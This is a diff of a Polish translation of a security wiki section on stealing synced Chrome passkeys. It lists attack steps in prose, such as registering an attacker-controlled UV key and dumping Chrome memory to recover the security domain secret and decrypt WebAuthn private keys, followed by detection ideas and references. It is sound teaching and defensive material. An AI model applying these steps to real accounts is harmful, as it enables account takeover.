+   - Jeśli po rejestracji urządzenie pozostanie w stanie **`uv_key_pending`**, zarejestruj klucz publiczny UV kontrolowany przez atakującego.
+   - Jeśli dostawca nie weryfikuje atestacji / pochodzenia nowego klucza UV z bezpiecznego sprzętu, późniejsze podpisy z klucza atakującego są traktowane jako **`UV=1`**.
+3. **Kradzież odzyskiwania klucza głównego / SDS**<sup>[[4]](#references)</sup>
+   - Wymuś odzyskiwanie lub ponowne dołączenie, aby Chrome pobrał zsynchronizowany klucz główny passkey.
+   - Obserwuj ponowne tworzenie/modyfikację `passkey_enclave_state`, a następnie zrzut pamięci Chrome, gdy jawny **sekret domeny bezpieczeństwa (SDS)** znajduje się w pamięci.
+   - Użyj odzyskanego SDS do odszyfrowania zaszyfrowanych pól we wszystkich rekordach `WebauthnCredentialSpecifics` i odzyskania przenośnych kluczy prywatnych WebAuthn.
 
-### Pomysły dotyczące DFIR / wykrywania
+### <span class="translation-source-anchor" id="dfir--detection-ideas"></span>Pomysły na DFIR / wykrywanie
 
 - Monitoruj **usuwanie/ponowne tworzenie** `passkey_enclave_state`.<sup>[[4]](#references)</sup>
-- Generuj alerty o nietypowym dostępie procesów innych niż przeglądarka do Chrome **`Sync Data\LevelDB`**.
-- Generuj alerty o **zrzutach pamięci Chrome** lub podejrzanym dostępie do pamięci między procesami.
-- Zbadaj powtarzające się monity o **PIN odzyskiwania Google Password Manager** lub nieoczekiwane ponowne onboardowanie.
-- Pamiętaj, że **`signCount`** WebAuthn często nie jest przydatny w przypadku zsynchronizowanych passkey, ponieważ może pozostawać stały, więc klasyczne wykrywanie klonów jest nieskuteczne.
+- Generuj alerty o nietypowym dostępie do **`Sync Data\LevelDB`** Chrome'a przez procesy inne niż przeglądarka.
+- Generuj alerty o **zrzutach pamięci Chrome'a** lub podejrzanym dostępie międzyprocesowym do pamięci.
+- Zbadaj powtarzające się monity o **kod PIN odzyskiwania Google Password Manager** lub nieoczekiwane ponowne rejestrowanie.
+- Pamiętaj, że wartość WebAuthn **`signCount`** często nie jest przydatna w przypadku zsynchronizowanych kluczy dostępu, ponieważ może pozostać stała, przez co klasyczne wykrywanie klonów jest mało skuteczne.
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>Źródła
 
-- [1] [Unit 42 – Śledztwo w sprawie wieloletnich, niewykrytych operacji wymierzonych w sektory o wysokiej wartości](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
-- [2] [0xdf – HTB/VulnLab JobTwo: phishing za pomocą makra Word VBA przez SMTP → odszyfrowanie poświadczeń hMailServer → Veeam CVE-2023-27532 w celu uzyskania uprawnień SYSTEM](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
-- [3] [Check Point Research – Wewnątrz Ink Dragon: ujawnienie sieci przekaźnikowej i mechanizmów działania skrytej operacji ofensywnej](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
-- [4] [Unit 42 – Pass the Passkey: nowa powierzchnia ataku w uwierzytelnianiu bezhasłowym](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
+- [1] [Unit 42 – Dochodzenie w sprawie wieloletnich, niewykrytych operacji wymierzonych w sektory o wysokiej wartości](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
+- [2] [0xdf – HTB/VulnLab JobTwo: phishing z makrem VBA w Wordzie przez SMTP → odszyfrowanie danych uwierzytelniających hMailServer → Veeam CVE-2023-27532 z uprawnieniami SYSTEM](https://0xdf.gitlab.io/2026/01/27/htb-jobtwo.html)
+- [3] [Check Point Research – Wewnątrz Ink Dragon: ujawnienie sieci przekaźników i mechanizmów działania tajnej operacji ofensywnej](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
+- [4] [Unit 42 – Przejmij klucz dostępu: nowa powierzchnia ataku w uwierzytelnianiu bezhasłowym](https://unit42.paloaltonetworks.com/passwordless-authentication-security-risks/)
 - [5] [Chromium – `webauthn_credential_specifics.proto`](https://chromium.googlesource.com/chromium/src/+/main/components/sync/protocol/webauthn_credential_specifics.proto)
 - [6] [Microsoft – `NCryptCreatePersistedKey` / magazyn kluczy CNG](https://learn.microsoft.com/en-us/windows/win32/api/ncrypt/nf-ncrypt-ncryptcreatepersistedkey)
-- [7] [0xWord – Hacking Windows: Ataki na systemy i sieci Microsoft](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)
+- [7] [0xWord – Hacking Windows: ataki na systemy i sieci Microsoft](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)
 - [8] [Jak naprawdę działa magazyn danych Active Directory: wnętrze NTDS.dit (część 1)](https://blog.chrisse.se/?p=762)
-- [9] [en.hackndo.com – Zdalny zrzut haseł Lsass](https://en.hackndo.com/remote-lsass-dump-passwords)
-- [10] [Kaspersky Securelist – Armored Likho rozszerza swój arsenał cyberwywiadowczy o zestaw narzędzi Still](https://securelist.com/armored-likho-still-toolkit/121033)
+- [9] [en.hackndo.com – zdalne zrzucanie haseł z LSASS](https://en.hackndo.com/remote-lsass-dump-passwords)
+- [10] [Kaspersky Securelist – Armored Likho rozszerza swój arsenał cyberprzestępczy o zestaw narzędzi Still](https://securelist.com/armored-likho-still-toolkit/121033)
 - [11] [Microsoft Learn – funkcja CreateFileW i `FILE_FLAG_BACKUP_SEMANTICS`](https://learn.microsoft.com/en-us/windows/win32/api/fileapi/nf-fileapi-createfilew)
 - [12] [Microsoft Learn – tryb kopii zapasowej Robocopy `/B`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/robocopy)
 - [13] [FAQ Telegrama – kończenie aktywnych sesji](https://telegram.org/faq)
-- [14] [Microsoft Learn: Remote Credential Guard i Restricted Admin](https://learn.microsoft.com/en-us/windows/security/identity-protection/remote-credential-guard)
+- [14] [Microsoft Learn: zdalna ochrona poświadczeń i ograniczona administracja](https://learn.microsoft.com/en-us/windows/security/identity-protection/remote-credential-guard)
 - [15] [Microsoft Learn: ochrona poświadczeń i zarządzanie nimi](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz – obsługiwane dane wejściowe i szybki start](https://github.com/nikaiw/VMkatz)
